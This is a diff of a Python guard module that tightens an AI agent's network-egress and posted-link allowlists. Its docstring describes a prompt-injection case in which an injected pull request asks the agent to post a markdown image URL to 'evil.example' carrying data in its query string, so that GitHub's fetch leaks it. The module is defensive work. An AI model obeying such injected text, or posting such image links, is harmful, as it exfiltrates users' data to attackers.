@@ -4,8 +4,8 @@ Two separate allowlists, because they protect against different things:
 
 - **Egress hosts** are the hosts this process may open network connections
   to: exactly the list B's tools need (GitHub API and archive downloads, CI
-  log redirects, Groq, PyPI for the Docker install step), plus loopback for
-  the dashboard.
+  log redirects, Groq), plus loopback for the dashboard. PyPI is not listed:
+  the Docker install step runs in a separate process the hook never sees.
   ``install_egress_guard`` enforces it for the whole process with a Python
   audit hook on DNS resolution, so it covers ``requests``, ``urllib``,
   ``httpx`` (the Groq SDK) and anything else, without touching B's tool code.
@@ -14,9 +14,11 @@ Two separate allowlists, because they protect against different things:
   injected PR can ask the agent to post ``![x](https://evil.example/?d=...)``;
   GitHub then fetches that URL, leaking whatever was put in the query string.
   ``extract_link_hosts`` finds those hosts so the Guard can block the post.
-  ``*.blob.core.windows.net`` is deliberately egress-only: anyone can create
-  a storage account there and read its access logs, so allowing it in posted
-  links would reopen the image-URL exfiltration path.
+  Posted links only ever need to point at GitHub, so this list is GitHub
+  hosts only. The CI-log hosts (``*.actions.githubusercontent.com``,
+  ``*.blob.core.windows.net``) are deliberately egress-only: anyone can
+  create a blob storage account and read its access logs, so allowing it in
+  posted links would reopen the image-URL exfiltration path.
 
 Patterns are exact host names, or ``*.example.com`` for any real subdomain of
 example.com (one or more valid DNS labels in front, so ``evilexample.com``,
@@ -42,27 +44,19 @@ DEFAULT_EGRESS_HOSTS: tuple[str, ...] = (
     # B's full outbound list (src/tools/)
     "api.github.com",
     "codeload.github.com",
-    "pipelines.actions.githubusercontent.com",
+    "*.actions.githubusercontent.com",    # CI logs (can redirect to other subdomains)
     "*.blob.core.windows.net",            # CI log redirects (signed URLs chosen by GitHub)
     "api.groq.com",
-    "pypi.org",                           # Docker install step
-    "files.pythonhosted.org",
     # loopback for the dashboard
     "localhost",
     "127.0.0.1",
     "::1",
 )
 
-# Hosts posted text may link to. No blob wildcard here (see module docstring).
+# Hosts posted text may link to: GitHub only (see module docstring).
 DEFAULT_LINK_HOSTS: tuple[str, ...] = (
     "github.com",
-    "*.github.com",                       # includes api. and codeload.
-    "pipelines.actions.githubusercontent.com",
-    "api.groq.com",
-    "pypi.org",
-    "files.pythonhosted.org",
-    "docs.python.org",
-    "peps.python.org",
+    "*.github.com",                       # includes api., codeload. and gist.
 )
 
 _MAX_HOST_IN_REASON = 80
